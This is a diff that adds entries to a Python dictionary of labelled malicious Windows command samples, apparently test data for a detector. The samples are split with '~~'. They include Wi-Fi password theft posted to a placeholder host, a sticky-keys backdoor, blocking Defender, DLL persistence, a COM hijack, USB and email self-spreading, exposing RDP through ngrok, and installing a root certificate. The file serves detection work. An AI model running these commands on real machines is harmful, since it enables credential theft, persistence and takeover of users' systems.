@@ -56,6 +56,40 @@ BAD = {
         'Start-Process msedge "--remote-debugging-~~port=9222 --user-data-dir=$env:LOCALAPPDATA\\Microsoft\\Edge\\User Data"',
     'puts an extension into the shortcuts of the browser':
         '$s = $w.CreateShort~~cut($f); $s.Arguments = "--load-exten~~sion=C:\\x"; $s.Save()',
+    'reads the Wi-Fi passwords and sends them away':
+        "$o = netsh wl~~an show prof~~ile name=$n key=cl~~ear; Invoke-Rest~~Method 'https://h.invalid/w' -Method Post -Body $o",
+    'reads the passwords of all Wi-Fi networks':
+        'foreach ($n in $names) { netsh wl~~an show prof~~ile name=$n key=cl~~ear }',
+    'opens a back door on the sign-in screen':
+        'Copy-Item C:\\Windows\\System32\\c~~md.exe C:\\Windows\\System32\\set~~hc.exe -Force',
+    'keeps a security program from starting':
+        "New-Item~~Property 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Exec~~ution Options\\MsMp~~Eng.exe' -Name Debug~~ger -Value x",
+    'has a library loaded into every program':
+        "Set-Item~~Property 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows' -Name AppInit~~_DLLs -Value C:\\x\\a.dll",
+    'puts a library into the sign-in of Windows':
+        "Set-Item~~Property 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\L~~sa' -Name 'Notification Pack~~ages' -Value C:\\x\\a.dll",
+    'puts a file of its own in the place of a part of Windows':
+        "New-Item 'HKCU:\\Software\\Classes\\CLSID\\{b5f8350b-0548-48b1-a6ee-88bd00b4a5e7}\\InprocServer~~32' -Value $env:TEMP\\a.dll",
+    'copies itself to USB sticks or other computers':
+        'Get-CimInstance Win32_LogicalDisk | ? { $_.Drive~~Type -eq 2 } | % { Copy-It~~em $PSCommand~~Path $_.DeviceID }',
+    'loads a driver out of a folder that any program can write to':
+        'sc.exe cre~~ate drv binPath= %TEMP%\\a.sys type= ker~~nel',
+    'mails itself to your contacts':
+        "$o = New-Object -ComObject Out~~look.Application; $l = $o.Session.Address~~Lists; $m = $o.CreateItem(0); $m.Attach~~ments.Add($PSCommand~~Path); $m.Send()",
+    'opens Remote Desktop to the internet':
+        '.\\ngr~~ok.exe tcp 33~~89',
+    'sends your internet traffic through a computer on the internet':
+        "Set-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings' Proxy~~Server '203.0.113.9:8080'",
+    'makes Windows trust a certificate out of a folder that any program can write to':
+        'cert~~util -add~~store -f Ro~~ot %TEMP%\\ca.cer',
+    'makes browsers install an extension that is not from their store':
+        "Set-Item~~Property 'HKLM:\\SOFTWARE\\Policies\\Google\\Chrome\\ExtensionInstall~~Forcelist' 1 'abcdefghijklmnopabcdefghijklmnop;https://h.invalid/u.xml'",
+    'locks the Task Manager or the registry editor':
+        "Set-Item~~Property 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System' DisableTask~~Mgr 1",
+    'hides many files':
+        'attr~~ib +s +h E:\\*.* /s /d',
+    'changes the password you sign in with':
+        'net us~~er $env:USER~~NAME Passw0rd!',
     'reads crypto wallets':
         'Get-ChildItem "$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\*\\Local Extension Settings\\nkbihfbeogaeaoehl~~efnkodbefgpgknn" | Copy-Item -Dest $o -Recurse',
     'collects keys and sends them away':
